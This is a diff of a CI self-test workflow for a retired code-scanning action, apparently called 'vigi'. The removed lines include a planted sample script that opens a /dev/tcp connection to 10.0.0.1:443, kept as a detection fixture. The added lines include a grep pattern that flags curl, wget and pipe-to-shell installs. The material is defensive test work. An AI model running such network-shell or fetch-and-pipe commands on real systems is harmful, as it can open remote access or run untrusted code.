@@ -7,50 +7,35 @@ permissions:
   contents: read
 
 jobs:
-  runs-and-flags:
+  # Vigilance 1.0 is retired. The action must stop the job and must not fetch,
+  # install or run anything.
+  retired-action-stops:
     runs-on: ubuntu-latest
     steps:
       - uses: actions/checkout@v4
 
-      # A folder with one file that reaches the network from a shell. vigi must
-      # flag it under the network-shell capability.
-      - name: plant a finding
-        run: |
-          mkdir -p sample
-          printf '#!/bin/sh\nexec 3<>/dev/tcp/10.0.0.1/443\n' > sample/back.sh
+      - name: a folder to scan
+        run: mkdir -p sample && printf 'hello\n' > sample/readme.txt
 
       - name: run the action
         id: vigi
+        continue-on-error: true
         uses: ./
         with:
           path: ./sample
-          deny: "network-shell"
-          fail-on-findings: "false"   # keep the self-test green while we assert
-          upload-sarif: "false"       # no code-scanning on the action's own repo
-
-      # The SARIF file must exist and hold one denied-capability result.
-      - name: assert SARIF
-        run: |
-          test -f vigi.sarif || { echo "no SARIF written"; exit 1; }
-          python3 - <<'PY'
-          import json
-          d = json.load(open("vigi.sarif"))
-          assert d["version"] == "2.1.0", d.get("version")
-          results = d["runs"][0]["results"]
-          assert any(r.get("ruleId") == "vigi/denied-capability" for r in results), results
-          print("SARIF ok:", len(results), "result(s)")
-          PY
-
-  clean-folder-passes:
-    runs-on: ubuntu-latest
-    steps:
-      - uses: actions/checkout@v4
-      - name: a folder with nothing to flag
-        run: mkdir -p clean && printf 'hello\n' > clean/readme.txt
-      - name: run the action on a clean folder
-        uses: ./
-        with:
-          path: ./clean
-          deny: "network-shell"
-          fail-on-findings: "true"
           upload-sarif: "false"
+
+      - name: assert the action failed and installed nothing
+        env:
+          OUTCOME: ${{ steps.vigi.outcome }}
+        run: |
+          test "$OUTCOME" = "failure" || { echo "the action did not stop the job: $OUTCOME"; exit 1; }
+          if command -v vigi >/dev/null 2>&1; then echo "a vigi binary is on PATH"; exit 1; fi
+          test ! -e /usr/local/bin/vigi || { echo "a vigi binary was installed"; exit 1; }
+          test ! -e vigi.sarif || { echo "a scan ran"; exit 1; }
+          test -z "${VIGI_BIN:-}" || { echo "VIGI_BIN is set"; exit 1; }
+          echo "ok: the action stopped and installed nothing"
+
+      - name: assert the install step holds no fetch
+        run: |
+          if grep -nE 'curl|wget|install\.sh|\| *(ba)?sh' action.yml; then echo "action.yml fetches or pipes"; exit 1; fi
